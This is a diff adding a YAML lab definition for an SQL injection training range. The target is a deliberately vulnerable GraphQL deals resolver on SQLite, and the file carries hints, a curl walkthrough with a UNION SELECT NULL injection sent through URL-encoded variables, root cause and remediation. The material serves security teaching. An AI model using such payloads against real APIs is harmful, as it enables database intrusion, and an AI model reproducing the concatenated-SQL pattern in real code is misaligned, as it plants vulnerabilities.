@@ -1,0 +1,85 @@
+# GQL-02 — Deals widget GET queries
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: GQL-02
+order: 42
+title: Deals widget GET queries
+category: graphql-api
+technique: union
+api: graphql
+difficulty: Beginner
+engine: sqlite
+optional: false
+cwe:
+- CWE-89
+summary: The query and its variables travel in the URL of a GET request.
+scenario: 'The Next page''s deals widget fetches its data with GET requests, so the edge can cache them: the GraphQL query
+  and its variables are URL parameters. The deals resolver concatenates the tag. This lab instance runs on SQLite.'
+objective: Make the deals query return a row in which every column is NULL.
+application:
+  feature: graphql.deals
+  feature_name: NexaMart Next GraphQL deals widget
+  route: GET /graphql (deals)
+  parameter: tag (GraphQL argument, sent in the URL)
+  query_context: String literal in WHERE … AND c.slug = '…'; 3 columns; SQLite
+  verbose_errors: false
+  entry_point: /graphql?query=…&variables=…
+completion:
+  validator: null_row
+  condition: The deals query returned a row in which every column is NULL.
+  evidence: The rows of the deals query are checked for a row made only of NULLs.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- UNI-01 helps.
+learning_objectives:
+- 'Send GraphQL over GET: URL-encoded query, variables as URL-encoded JSON.'
+- UNION through a GraphQL argument, with nullable result fields.
+accounts: []
+hints:
+- 'Open <code>/next</code> with the browser''s developer tools: what does the deals widget request?'
+- Change <code>tag</code> inside the <code>variables</code> parameter. Add a quote.
+- Three columns. The Deal type's fields are nullable.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the API answers from the live store, not your lab. (If you sign in later, copy the cookie again: signing in changes
+      it.)'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'The deals widget''s request, copied from the browser''s network tab:'
+    code: |-
+      curl -s -b "$C" -G "$SHOP/graphql" \
+        --data-urlencode 'query=query Deals($tag: String!) { deals(tag: $tag) { sku name price } }' \
+        --data-urlencode 'variables={"tag":"audio"}'
+  - text: 'A quote in the tag gives an internal error. Three columns come back; add a row of three NULLs:'
+    code: |-
+      curl -s -b "$C" -G "$SHOP/graphql" \
+        --data-urlencode 'query=query Deals($tag: String!) { deals(tag: $tag) { sku name price } }' \
+        --data-urlencode "variables={\"tag\":\"x' UNION SELECT NULL,NULL,NULL--\"}"
+  - text: 'The answer includes <code>{"sku": null, "name": null, "price": null}</code>. Solved.'
+source_to_sink:
+- 'Source: tag (GraphQL argument, sent in the URL) — sent to GET /graphql (deals).'
+- 'Feature: NexaMart Next GraphQL deals widget.'
+- While this lab runs in vulnerable mode the resolver dispatches to deals() in vulnerable/api_graphql.py; otherwise the
+  parameterised deals() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in WHERE … AND c.slug = ''…''; 3 columns) and executed
+  by Database.raw() on SQLite 3, as this lab''s own least-privilege account.'
+- 'Observed: The deals query returned a row in which every column is NULL.'
+root_cause: 'The resolver builds its SQL statement by inserting the tag into the query text. GET or POST makes no difference
+  to that: the arguments are the same input, only carried in the URL.'
+remediation: 'Bind the tag as a driver parameter, as deals() in repositories/api.py does. Allow only queries over GET, and
+  consider persisted (allow-listed) queries for public widgets. Defence in depth: a least-privilege database account per
+  application, statement timeouts and generic error messages.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the SQLite 3 template, creates
+    a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up, so any
+    shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution viewed)
+    is kept.
+code:
+  vulnerability: NXV-GQL-02
+  vulnerable: nexamart.storefront.vulnerable.api_graphql.deals
+  secure: nexamart.storefront.repositories.api.deals
+regression_test: tests/test_labs.py::x_gql02
